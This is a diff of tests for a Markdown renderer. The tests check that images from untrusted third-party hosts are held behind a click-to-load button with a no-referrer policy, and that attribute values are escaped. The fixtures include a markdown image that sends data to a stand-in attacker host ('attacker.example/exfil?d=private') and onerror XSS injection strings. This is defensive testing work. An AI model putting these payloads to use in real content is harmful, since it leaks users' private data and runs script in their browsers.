@@ -666,6 +666,32 @@ describe("MarkdownRenderer link text formatting", () => {
 
     const img = document.querySelector("img.markdown-image")
     expect(img).toHaveAttribute("src", "https://cdn.heyditto.ai/pic.png")
+    expect(img).toHaveAttribute("referrerpolicy", "no-referrer")
+  })
+
+  it("defers third-party remote images behind a click-to-load gate (P2-5)", () => {
+    render(() => (
+      <MarkdownRenderer>
+        {"![secret leak](https://attacker.example/exfil?d=private)"}
+      </MarkdownRenderer>
+    ))
+
+    // Must NOT auto-load an <img> for an untrusted third-party host.
+    expect(document.querySelector("img.markdown-image")).toBeNull()
+    const btn = document.querySelector(
+      "button.markdown-load-external-image"
+    ) as HTMLButtonElement | null
+    expect(btn).not.toBeNull()
+    expect(btn?.textContent).toContain("attacker.example")
+
+    // Clicking explicitly swaps in the <img> with no-referrer.
+    fireEvent.click(btn!)
+    const img = document.querySelector("img.markdown-image")
+    expect(img).toHaveAttribute(
+      "src",
+      "https://attacker.example/exfil?d=private"
+    )
+    expect(img).toHaveAttribute("referrerpolicy", "no-referrer")
   })
 
   it("only preserves safe inline emphasis tags in link text", () => {
@@ -744,14 +770,14 @@ describe("MarkdownRenderer attribute escaping", () => {
   it.each([
     [
       "image alt",
-      `![a" onerror="window.__xss=1](https://invalid.invalid/x)`,
+      `![a" onerror="window.__xss=1](https://cdn.heyditto.ai/x)`,
       "img",
       "alt",
       `a" onerror="window.__xss=1`,
     ],
     [
       "image title",
-      `![pic](https://invalid.invalid/x 't" onerror="window.__xss=1')`,
+      `![pic](https://cdn.heyditto.ai/x 't" onerror="window.__xss=1')`,
       "img",
       "title",
       `t" onerror="window.__xss=1`,
